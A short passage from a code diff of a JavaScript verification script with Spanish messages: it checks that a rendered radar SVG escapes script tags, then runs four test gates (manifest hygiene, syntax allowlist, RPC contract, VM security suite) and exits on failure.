+  assert.ok(svg.includes('<svg') && !svg.includes('<script>'), 'Radar SVG debe renderizar y escapar etiquetas');
+
+  console.log('✓ Gate 4: Suite de seguridad y regresión en VM (10 bloques) OK');
+}
+
+try {
+  runManifestAndHygieneGate();
+  runSyntaxAndAllowlistGate();
+  runRpcContractGate();
+  runVmSecurityAndRegressionSuite();
+  console.log('\n✅ TODAS LAS VERIFICACIONES SUPERADAS CORRECTAMENTE');
+} catch (err) {
+  console.error('\n❌ ERROR DE VERIFICACIÓN:', err && err.stack ? err.stack : err);
+  process.exit(1);
+}
